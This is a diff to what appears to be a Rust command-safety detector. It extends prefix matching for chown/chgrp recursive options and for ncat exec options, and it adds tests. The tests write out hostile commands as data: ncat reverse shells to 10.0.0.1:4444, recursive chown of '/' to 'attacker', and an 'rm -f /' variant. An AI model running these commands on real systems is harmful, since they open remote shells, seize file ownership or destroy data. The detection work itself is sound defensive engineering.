@@ -1288,7 +1288,9 @@ fn chown_bad(args: &[Word]) -> bool {
     let mut ops: Vec<&str> = Vec::new();
     for w in args {
         let t = w.text.as_str();
-        if t == "--recursive" {
+        // GNU chown/chgrp take any unambiguous prefix of a long option: `--rec` to `--recursive` (`--re` is
+        // ambiguous with `--reference`).
+        if t.len() >= 5 && "--recursive".starts_with(t) {
             rec = true;
         } else if t.starts_with("--") {
             continue;
@@ -1304,11 +1306,10 @@ fn chown_bad(args: &[Word]) -> bool {
 }
 
 fn nc_exec_flag(t: &str) -> bool {
-    if matches!(t, "--exec" | "--sh-exec")
-        || t.starts_with("--exec=")
-        || t.starts_with("--sh-exec=")
-    {
-        return true;
+    if let Some(long) = t.strip_prefix("--") {
+        // ncat takes any unambiguous prefix of a long option (`--ex`, `--sh`), its value attached with `=`.
+        let name = long.split_once('=').map_or(long, |(n, _)| n);
+        return name.len() >= 2 && ("exec".starts_with(name) || "sh-exec".starts_with(name));
     }
     // A cluster of flags, the last of which may carry its argument attached (`-e/bin/sh`, `-vce`).
     t.starts_with('-')
@@ -1790,6 +1791,30 @@ mod tests {
         let t = "rm --recurs -f /";
         assert!(has(t, DESTRUCTIVE, t));
         assert!(found("rm --force /").is_empty());
+    }
+
+    #[test]
+    fn r4_chown_long_option_prefix() {
+        for t in [
+            "chown --rec attacker:attacker /",
+            "chgrp --recur wheel /etc",
+        ] {
+            assert!(has(t, PRIVILEGE, t), "{t}");
+        }
+        assert!(found("chown --verbose nobody /").is_empty());
+    }
+
+    #[test]
+    fn r4_ncat_long_option_prefix() {
+        for t in [
+            "ncat --sh /bin/sh 10.0.0.1 4444",
+            "ncat --ex=/bin/bash 10.0.0.1 4444",
+            "ncat --sh-exec=/bin/sh 10.0.0.1 4444",
+            "ncat --exec /bin/sh 10.0.0.1 4444",
+        ] {
+            assert!(has(t, REVERSE, t), "{t}");
+        }
+        assert!(found("ncat --ssl example.com 443").is_empty());
     }
 
     fn has_variant(text: &str, variant: &str) -> bool {
